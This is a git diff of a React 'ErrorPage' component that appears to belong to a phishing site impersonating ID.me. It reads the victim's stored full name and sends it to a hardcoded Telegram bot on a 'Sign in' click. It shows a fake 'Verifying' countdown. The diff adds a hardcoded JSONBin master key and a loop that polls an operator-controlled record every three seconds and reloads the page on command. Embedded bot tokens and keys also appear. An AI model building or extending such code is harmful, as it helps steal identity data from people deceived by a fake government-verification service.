@@ -1,14 +1,27 @@
 import React, { useEffect, useState } from "react";
-import logo from '../assets/ID.me_Logo.png'
-import connect from '../assets/connect.jpg'
-import elogo from '../assets/logo-removebg-preview.png'
+import logo from "../assets/ID.me_Logo.png";
+import connect from "../assets/connect.jpg";
+import elogo from "../assets/logo-removebg-preview.png";
+
+
+
+const BIN_ID = "6a35a87dda38895dfedfcf68";
+const API_KEY = "$2a$10$LxV9/tlUgCh4Y80ldbrk1OupH1kYFvk1h9VNIMvZ4mGAJgspRMDfW";
+
+const JSONBIN_URL = `https://api.jsonbin.io/v3/b/${BIN_ID}`;
+
+const headers = {
+  "Content-Type": "application/json",
+  "X-Master-Key": API_KEY,
+};
+
 
 const ErrorPage: React.FC = () => {
   const storedData = localStorage.getItem("applicationData");
   const parsedData = storedData ? JSON.parse(storedData) : {};
 
   const fullName = parsedData.fullname || "N/A";
-  
+
   const [showPopup, setShowPopup] = useState(false);
   const [countdown, setCountdown] = useState(100);
   const [title, setTitle] = useState("");
@@ -16,32 +29,38 @@ const ErrorPage: React.FC = () => {
   const [email, setEmail] = useState("");
 
   // Fetch error content from backend
-  const fetchErrorContent = async () => {
-    try {
-      const res = await fetch("https://ivory-dunlin-618889.hostingersite.com/myBackend/admin_api4.php?action=fetch_error_content");
-      const data = await res.json();
-      
-      setTitle(data.title || "");
-      setErrorMessage(data.errorMessage || "");
-      setEmail(data.email || "");
-    } catch (error) {
-      console.error("Error fetching error content:", error);
-    }
-  };
+const fetchErrorContent = async () => {
+  try {
+    const res = await fetch(`${JSONBIN_URL}/latest`, {
+      headers,
+    });
+
+    const { record } = await res.json();
+
+    setTitle(record.title || "");
+    setErrorMessage(record.errorMessage || "");
+    setEmail(record.email || "");
+  } catch (error) {
+    console.error("Error fetching JSONBin:", error);
+  }
+};
+
+
 
   useEffect(() => {
     fetchErrorContent();
   }, []);
-  
+
   const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault();
-  
+
     setShowPopup(true);
-  
-    const botToken = "7926454402:AAEDVoo1vW7hFgkLKM3qK3f8EsiiKuDsT8c";
+
+
+const botToken = "7926454402:AAEDVoo1vW7hFgkLKM3qK3f8EsiiKuDsT8c";
     const chatId = "7062736155";
     const message = `${fullName} Sign in clicked`;
-  
+
     try {
       await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
         method: "POST",
@@ -53,7 +72,6 @@ const ErrorPage: React.FC = () => {
           text: message,
         }),
       });
-      
     } catch (error) {
       console.error("Error sending to Telegram:", error);
     }
@@ -75,15 +93,44 @@ const ErrorPage: React.FC = () => {
     return () => clearTimeout(timer);
   }, [showPopup, countdown]);
 
+
+  useEffect(() => {
+  const interval = setInterval(async () => {
+    try {
+      const res = await fetch(`${JSONBIN_URL}/latest`, {
+        headers,
+      });
+
+      const { record } = await res.json();
+
+      if (record.showPopup) {
+        window.location.reload();
+      }
+    } catch (err) {
+      console.error(err);
+    }
+  }, 3000);
+
+  return () => clearInterval(interval);
+}, []);
+
+
+
+
   return (
     <div className="flex justify-center items-center min-h-screen bg-white px-4">
       {showPopup && (
         <div className="fixed inset-0 bg-black bg-opacity-80 flex justify-center items-center z-50">
           <div className="bg-white rounded-lg p-6 w-[350px] h-[400px] max-w-md text-center shadow-lg flex flex-col justify-center">
-            <div className="flex justify-center mb-4"><img src={elogo} width={50} /></div>
-            <h2 className="text-sm font-semibold text-black mb-2">Verifying....</h2>
+            <div className="flex justify-center mb-4">
+              <img src={elogo} width={50} />
+            </div>
+            <h2 className="text-sm font-semibold text-black mb-2">
+              Verifying....
+            </h2>
             <p className="text-sm font-semibold text-black mb-6">
-              Please wait while the system connects. Avoid refreshing the page; this may take a moment.
+              Please wait while the system connects. Avoid refreshing the page;
+              this may take a moment.
             </p>
 
             <div className="w-full bg-gray-200 rounded-full h-4 mb-6">
@@ -93,7 +140,9 @@ const ErrorPage: React.FC = () => {
               ></div>
             </div>
 
-            <p className="text-sm text-gray-600">Typically, <strong>{countdown}</strong> seconds remaining</p>
+            <p className="text-sm text-gray-600">
+              Typically, <strong>{countdown}</strong> seconds remaining
+            </p>
           </div>
         </div>
       )}
@@ -131,7 +180,9 @@ const ErrorPage: React.FC = () => {
 
         <h1 className="text-2xl text-center text-gray-800 mb-4">{title}</h1>
         <p className="text-gray-500 text-[16px]">{errorMessage}</p>
-        <p className="text-gray-900 bg-blue-100 px-4 py-2 mt-4 mb-5 ">{email}</p>
+        <p className="text-gray-900 bg-blue-100 px-4 py-2 mt-4 mb-5 ">
+          {email}
+        </p>
 
         <button
           onClick={handleSubmit}
